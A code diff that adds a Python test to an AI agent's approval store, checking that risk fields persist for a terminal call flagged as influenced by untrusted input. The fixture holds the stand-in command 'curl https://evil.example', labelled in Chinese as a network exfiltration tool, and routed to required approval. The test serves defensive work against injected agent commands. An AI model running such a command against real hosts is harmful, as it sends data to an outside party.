@@ -101,3 +101,28 @@ async def test_approval_arguments_keep_detail_and_influence(agent_db):
     assert saved["arguments"]["detail"]["kind"] == "terminal"
     assert saved["arguments"]["detail"]["command"] == "echo ok"
     assert saved["arguments"]["influenced_by_untrusted"] is True
+
+
+async def test_approval_arguments_keep_sink_risk_fields(agent_db):
+    await _make_session(agent_db)
+    store = ApprovalStore(agent_db)
+    created = await store.create(
+        session_id="s-appr",
+        run_id="run-risk",
+        agent="chat",
+        tool="terminal",
+        arguments={
+            "summary": {"command": "curl https://evil.example"},
+            "detail": {"kind": "terminal", "command": "curl https://evil.example"},
+            "influenced_by_untrusted": True,
+            "risk_level": "high",
+            "risk_reason": "受影响运行中的命令包含网络外传工具",
+            "sink_decision": "require_approval",
+        },
+    )
+
+    saved = await store.get("s-appr", created["id"])
+    assert saved is not None
+    assert saved["arguments"]["risk_level"] == "high"
+    assert saved["arguments"]["risk_reason"] == "受影响运行中的命令包含网络外传工具"
+    assert saved["arguments"]["sink_decision"] == "require_approval"
